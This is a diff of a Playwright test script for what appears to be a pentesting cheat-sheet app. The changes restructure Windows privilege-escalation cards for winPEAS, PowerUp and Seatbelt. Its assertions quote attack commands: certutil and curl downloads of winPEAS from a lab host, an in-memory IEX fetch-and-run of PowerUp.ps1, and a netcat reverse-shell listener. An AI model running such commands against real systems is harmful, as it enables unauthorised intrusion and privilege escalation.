@@ -435,21 +435,31 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
               &&(()=>{const hex=v=>v.trim().replace(/^#(..)(..)(..)$/,(m,r,g,bb)=>'rgb('+parseInt(r,16)+', '+parseInt(g,16)+', '+parseInt(bb,16)+')');const cs=getComputedStyle(b.closest('.task-card'));const bg=getComputedStyle(b.querySelector('.kali-badge')).backgroundColor;return bg===hex(cs.getPropertyValue('--cat-deep'))||bg===hex(cs.getPropertyValue('--cat'))})()"""))
     alts = js("""const c=document.querySelector('.task-card[data-id="v3-sa-37"]');
         return [...c.querySelectorAll('.cmd-list > .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent)""")
-    # 2026-12-12 (v9): v3-sa-37 restructured - PowerUp is the in-memory fallback
-    # under the wp.exe CHECK, not its own transfer/check/run block. Seatbelt is
-    # a collapsed OPTIONAL section at the bottom (one step pointer + chain folded).
+    # 2026-12-12 (v9): v3-sa-37 is winPEAS-only. PowerUp + Seatbelt split off
+    # to its own bulked card v3-sa-37b, which carries the use + read for both.
+    # v4-wpe-read is gone; winPEAS reading lives on v3-sa-37 itself.
     j37 = js("return data.find(i=>i.id==='v3-sa-37')")
-    pu_fallbacks = [a for a in j37['alternatives'] if a.get('section') == 'CHECK' and 'PowerUp' in a.get('cmd', '')]
-    chk('PowerUp is a fallback under CHECK (in-memory IEX), not its own transfer block',
-        any(a.get('fallback') and 'IEX(New-Object' in a['cmd'] and 'Invoke-AllChecks' in a['cmd'] and 'MISSING' in (a.get('useWhen') or '') for a in pu_fallbacks)
-        and not any(a['cmd'].startswith('cmd /c "copy \\\\tsclient\\evil\\PowerUp.ps1') for a in j37['alternatives']),
-        str([a['cmd'][:60] for a in pu_fallbacks]))
-    opt_sec = [a for a in j37['alternatives'] if 'OPTIONAL' in (a.get('section') or '').upper()]
-    chk('Seatbelt section renamed and collapsed-by-default: one step explainer + every chain item fallback:true',
-        opt_sec and opt_sec[0].get('step') is True and 'EXTRA CONTEXT' in opt_sec[0]['section']
-        and all(a.get('fallback') or a.get('step') for a in opt_sec)
-        and any('Seatbelt.exe' in a.get('cmd', '') for a in opt_sec),
-        str([(a.get('step', False), a.get('fallback', False), a['cmd'][:40]) for a in opt_sec[:4]]))
+    j37b = js("return data.find(i=>i.id==='v3-sa-37b')")
+    chk('v3-sa-37 is winPEAS-only: no PowerUp or Seatbelt commands, no OPTIONAL section',
+        not any('PowerUp' in (a.get('cmd') or '') or 'Seatbelt' in (a.get('cmd') or '') or 'sb.exe' in (a.get('cmd') or '') for a in j37['alternatives'])
+        and not any('OPTIONAL' in (a.get('section') or '').upper() for a in j37['alternatives'])
+        and 'winPEAS' in j37['title'] and 'PowerUp' not in j37['title'],
+        str([s for s in {a.get('section') for a in j37['alternatives']} if s]))
+    read_leads = [a for a in j37['alternatives'] if a.get('section') == 'READ' and a.get('step') and a.get('links')]
+    chk('v3-sa-37 READ section now carries the winPEAS reading leads (link steps to the exploit cards)',
+        len(read_leads) >= 5
+        and any(l[0] == 'v3-sa-39' for a in read_leads for l in a['links'])
+        and any(l[0] == 'v3-sa-37b' for a in read_leads for l in a['links']),
+        str([a['links'][0] for a in read_leads]))
+    chk('v3-sa-37b exists and carries both PowerUp and Seatbelt (bulked card)',
+        j37b is not None and 'PowerUp' in j37b['title'] and 'Seatbelt' in j37b['title']
+        and any('POWERUP' in (a.get('section') or '') for a in j37b['alternatives'])
+        and any('SEATBELT' in (a.get('section') or '') for a in j37b['alternatives'])
+        and any("IEX(New-Object" in (a.get('cmd') or '') and 'PowerUp.ps1' in a['cmd'] for a in j37b['alternatives'])
+        and any('sb.exe' in (a.get('cmd') or '') for a in j37b['alternatives']),
+        str({a.get('section') for a in j37b['alternatives']}))
+    chk('v4-wpe-read is deleted and nothing links at it',
+        not js("return data.some(i=>i.id==='v4-wpe-read'||(i.seeAlso||[]).some(s=>s.id==='v4-wpe-read'))"))
     on = js("return [...document.querySelectorAll('.task-card[data-id=\"v3-sa-37\"] .access-bar:not(.shell-bar) .access-chip')].map(c=>c.textContent)")
     chk('WinPEAS picker: cmd (rev shell) · PowerShell (evil-winrm) · RDP', on[1:] == ['cmd (rev shell)', 'PowerShell (evil-winrm)', 'RDP'], str(on))
     js("setAccessChoice('v3-sa-37','PowerShell (evil-winrm)');renderAll()"); page.wait_for_timeout(500)
@@ -469,22 +479,23 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         and any(c == 'cmd /c "start /b %TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"' for c, _ in sb['fold'])
         and any(c == 'cmd /c "taskkill /F /IM wp.exe"' and 'hung >10 min' in t for c, t in sb['fold'])
         and not any(c.startswith(('download ', 'upload ', 'Invoke-Binary')) for c in sb['steps'] + [f for f, _ in sb['fold']]), str(sb['steps']))
-    # 2026-12-12: shell route - winPEAS chain unchanged; Seatbelt is now the collapsed
-    # OPTIONAL - EXTRA CONTEXT section (one step explainer, all commands folded).
-    chk('shell route: winPEAS chain intact, curl/iwr folded; Seatbelt lines live only in the OPTIONAL fold, with a step explainer on the main path',
+    # 2026-12-12: shell route - winPEAS chain intact; Seatbelt lives on v3-sa-37b now
+    chk('shell route on v3-sa-37: winPEAS chain intact, curl/iwr folded; NO Seatbelt lines anywhere on this card',
         any(c.startswith('cmd /c "certutil -urlcache -f http://10.0.0.1:8081/winPEASx64.exe ') for c in sb['steps'])
         and any(c.startswith('cmd /c "curl http://10.0.0.1:8081/winPEASx64.exe -o ') for c, _ in sb['fold'])
         and any(c.startswith('cmd /c "certutil -urlcache -f http://10.0.0.1:8081/winPEAS.bat') and 'AV' in t for c, t in sb['fold'])
-        and not any('Seatbelt.exe' in c or 'sb.exe' in c for c in sb['steps'])
-        and any('Seatbelt' in c and ('winPEAS missed' in t or 'extra context' in t) for c, t in sb['fold'])
-        and any(c == 'cmd /c "%TEMP%\\sb.exe -group=user > %TEMP%\\sb.txt 2>&1"' for c, _ in sb['fold']),
+        and not any('Seatbelt' in c or 'sb.exe' in c for c in sb['steps'] + [f for f, _ in sb['fold']]),
         str(sb['steps']))
     chk('no dir-based file check left on any card',
         not js("return data.some(i=>(i.commands||[]).concat(i.alternatives||[]).some(a=>a.cmd.startsWith('cmd /c \\\"dir C:')))"))
-    rd = js("""const r=data.find(i=>i.id==='v4-wpe-read');return [r.title,r.alternatives.filter(a=>a.step).map(a=>a.links.map(l=>l[0]))]""")
-    chk('reading card renamed for all three tools, with PowerUp and Seatbelt blocks linking their cards',
-        rd[0].startswith('Reading winPEAS / PowerUp / Seatbelt') and ['v3-sa-38', 'v3-wpe-10', 'v3-sa-42'] in rd[1]
-        and ['v3-sa-41', 'v3-sa-39'] in rd[1], str(rd))
+    # 2026-12-12: v4-wpe-read deleted; its leads live on v3-sa-37 (winPEAS reading)
+    # and v3-sa-37b (PowerUp + Seatbelt reading). Assert leads on both cards instead.
+    w37 = js("""const r=data.find(i=>i.id==='v3-sa-37');return r.alternatives.filter(a=>a.step&&a.section==='READ').map(a=>a.links.map(l=>l[0]))""")
+    w37b = js("""const r=data.find(i=>i.id==='v3-sa-37b');return r.alternatives.filter(a=>a.step&&a.links).map(a=>a.links.map(l=>l[0]))""")
+    chk('winPEAS reading leads on v3-sa-37 route to the exploit cards',
+        ['v3-sa-39'] in w37 and ['v3-wpe-1'] in w37 and ['v3-sa-41'] in w37 and ['v3-sa-37b'] in w37, str(w37))
+    chk('v3-sa-37b (PowerUp + Seatbelt) carries the reading leads for both tools',
+        ['v3-sa-38', 'v3-wpe-10', 'v3-sa-42'] in w37b and ['v3-sa-41', 'v3-sa-39'] in w37b, str(w37b))
     js("setAccessChoice('v3-sa-37','RDP');renderAll()"); page.wait_for_timeout(300)
     lst = js("return data.flatMap(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);return L.map((c,n)=>c.cmd==='sudo rlwrap nc -lvnp 443'?[i.id,(L[n+1]||{}).cmd]:null).filter(Boolean)})")
     chk('every sudo rlwrap listener is followed by the plain sudo nc fallback', lst and all(n == 'sudo nc -lvnp 443' for _, n in lst), str(lst[:3]))
@@ -596,10 +607,11 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     allow = ["xfreerdp3 /v:", 'net localgroup administrators', 'sc.exe qc <ServiceName>', 'cmd /c "sc.exe stop <ServiceName> && sc.exe start <ServiceName>"', 'cmdkey /list']
     chk('Windows tabs: repeated commands are only the allowlisted / role-twin ones',
         all(any(d.startswith(a) for a in allow) for d in dup), str(dup))
-    links = js("""const L=id=>data.find(i=>i.id===id).commands.concat(data.find(i=>i.id===id).alternatives).filter(a=>a.step&&a.links).flatMap(a=>a.links.map(l=>l[0]));
-        return {sa37:L('v3-sa-37'),k42c:L('v3-sa-42c'),read:L('v4-wpe-read'),pot:L('v3-sa-39'),grp:L('v3-sa-42b'),svc:L('v3-sa-38'),sch:L('v3-sa-40'),post:L('v3-sa-postwin-standalone')}""")
-    chk('the removed copies became link steps to their home cards',
-        {'v3-wpe-0', 'v4-wpe-read'} <= set(links['sa37']) and 'v3-wpe-0' in links['k42c'] and 'v3-sa-39' in links['read']
+    # 2026-12-12: v4-wpe-read deleted; its leads live on v3-sa-37 + v3-sa-37b.
+    links = js("""const L=id=>{const r=data.find(i=>i.id===id);return r?r.commands.concat(r.alternatives).filter(a=>a.step&&a.links).flatMap(a=>a.links.map(l=>l[0])):[]};
+        return {sa37:L('v3-sa-37'),k42c:L('v3-sa-42c'),pot:L('v3-sa-39'),grp:L('v3-sa-42b'),svc:L('v3-sa-38'),sch:L('v3-sa-40'),post:L('v3-sa-postwin-standalone')}""")
+    chk('the removed copies became link steps to their home cards (v3-sa-37 now points at v3-sa-37b instead of v4-wpe-read)',
+        {'v3-wpe-0', 'v3-sa-37b'} <= set(links['sa37']) and 'v3-wpe-0' in links['k42c']
         and 'v3-sa-42b' in links['pot'] and 'v3-wpe-1' in links['grp'] and 'v3-wpe-10' in links['svc']
         and 'v3-wpe-11' in links['sch'] and 'v8-sa-proof-win' in links['post'], str(links))
 
